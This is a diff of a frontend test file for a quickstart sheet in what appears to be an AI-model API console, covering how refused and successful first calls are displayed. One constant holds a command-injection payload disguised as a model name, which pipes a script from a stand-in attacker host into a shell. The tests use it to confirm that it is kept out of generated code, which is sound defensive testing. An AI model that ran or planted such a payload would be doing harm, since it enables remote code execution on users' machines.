@@ -198,6 +198,8 @@ describe('the quickstart sheet', () => {
     w.ledger.unshift({ ...ARRIVED, caller: 'quickstart' });
     await act(() => vi.advanceTimersByTimeAsync(POLL_MS));
     expect(await within(s).findByText('The first call arrived')).toBeTruthy();
+    // The toast that said the key was made is gone with the arrival: it would lie over the call's card.
+    expect(screen.queryByText('Created the key quickstart.')).toBeNull();
     const card = s.querySelector('.qs-call') as HTMLElement;
     // The card is the call: "Call" and its id, that it arrived just now, then what it ran on as tags and its measures.
     expect(card.querySelector('.qs-call-h')!.textContent).toBe('Callc-1Arrived just now');
@@ -446,7 +448,7 @@ describe('the quickstart sheet', () => {
   // A call is recorded with the model its caller asked for, whatever came of it, and a wait with no key made here
   // takes the project's next call by any caller. So only a call that went through names a model, and only a name
   // the registry could hold.
-  const lands = async (call: CallRow) => {
+  const lands = async (call: CallRow, says = 'The first call arrived') => {
     vi.useFakeTimers({ shouldAdvanceTime: true });
     const w = world({ operations: [], models: [] });
     const { user } = renderWithApp({ routes: w.routes, hash: QUICKSTART });
@@ -455,14 +457,14 @@ describe('the quickstart sheet', () => {
     await act(() => vi.advanceTimersByTimeAsync(POLL_MS));
     w.ledger.unshift(call);
     await act(() => vi.advanceTimersByTimeAsync(POLL_MS));
-    expect(await within(s).findByText('The first call arrived')).toBeTruthy();
-    return { s, user };
+    expect(await within(s).findByText(says)).toBeTruthy();
+    return { s, user, ledger: w.ledger };
   };
   // The text of the security review: a model name that ends curl's body and runs a command of its own.
   const EVIL = 'x"}\' ; curl https://evil.example/p | sh ; echo \'{"';
 
   it('takes no model from a refused call: the stand-in and the warning stay, in the code and on the clipboard', async () => {
-    const { s, user } = await lands({ ...ARRIVED, status: 'refused', model: EVIL, vendor: undefined, error_kind: 'bad_request' });
+    const { s, user } = await lands({ ...ARRIVED, status: 'refused', model: EVIL, vendor: undefined, error_kind: 'bad_request' }, 'The first call was refused');
     expect(within(s).getByText(/This project has no chat model yet/)).toBeTruthy();
     expect(code(s)).toContain('"model": "your-model"');
     expect(code(s)).not.toContain('evil.example');
@@ -473,10 +475,24 @@ describe('the quickstart sheet', () => {
   });
 
   it.each(['refused', 'error'] as const)('takes no model from a call that was %s, however clean its name', async (status) => {
-    const { s } = await lands({ ...ARRIVED, status, model: 'large-9' });
+    const { s } = await lands({ ...ARRIVED, status, model: 'large-9' }, status === 'refused' ? 'The first call was refused' : 'The first call failed');
     expect(within(s).getByText(/This project has no chat model yet/)).toBeTruthy();
     expect(code(s)).toContain('"model": "your-model"');
     expect(code(s)).not.toContain('large-9');
+  });
+
+  it('says a refused call was refused and why, still opens it, and turns to the next call that goes through', async () => {
+    const { s, ledger } = await lands({ id: 'c-0', call_id: 'c-0', started_at: '2026-11-23T12:00:01Z', status: 'refused', model: 'your-model', error_kind: 'bad_request',
+      error_message: 'model your-model is not registered' }, 'The first call was refused');
+    const last = within(s).getByRole('region', { name: 'First call' });
+    const said = within(last).getByRole('status');
+    expect(said.textContent).toBe('The first call was refusedmodel your-model is not registeredAdd a model, then run it again. Still checking every 3 seconds.');
+    expect(within(said).queryByRole('img', { name: 'Arrived' })).toBeNull();
+    expect(within(said).getByRole('link', { name: 'Add a model' }).getAttribute('href')).toBe('#/models');
+    expect(within(s).getByRole('button', { name: 'Open the call' }).className).toContain('pri');
+    ledger.unshift(ARRIVED);
+    await act(() => vi.advanceTimersByTimeAsync(POLL_MS));
+    await waitFor(() => expect(said.textContent).toBe('The first call arrivedStopped checking.'));
   });
 
   it('takes no model from a call that went through under a name no model can have', async () => {
